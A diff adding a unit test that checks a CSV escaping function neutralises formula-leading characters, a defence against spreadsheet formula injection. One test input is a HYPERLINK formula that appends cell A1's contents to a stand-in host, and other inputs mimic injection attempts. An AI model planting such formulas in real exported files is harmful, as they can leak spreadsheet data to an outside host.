@@ -41,4 +41,16 @@ describe('CSV Serialization Utility (F-09 / AC-94 / TEST-94)', () => {
     expect(lines[1]).toContain('"MEALS: Client ""VIP"" Lunch (1500.00)"');
     expect(lines[1]).toContain('1500.00');
   });
+
+  it('TEST-94c / AC-94: neutralizes formula-leading characters (=, +, -, @, tab, CR) before RFC 4180 quoting', () => {
+    expect(escapeCsvCell('=HYPERLINK("http://example.invalid/"&A1,"x")')).toBe(
+      '"\'=HYPERLINK(""http://example.invalid/""&A1,""x"")"'
+    );
+    expect(escapeCsvCell('+1234')).toBe("'+1234");
+    expect(escapeCsvCell('-100')).toBe("'-100");
+    expect(escapeCsvCell('@SUM(A1:A2)')).toBe("'@SUM(A1:A2)");
+    expect(escapeCsvCell('\tcmd')).toBe("'\tcmd");
+    expect(escapeCsvCell('\rcmd')).toBe('"\'\rcmd"');
+    expect(escapeCsvCell('4500.50')).toBe('4500.50');
+  });
 });
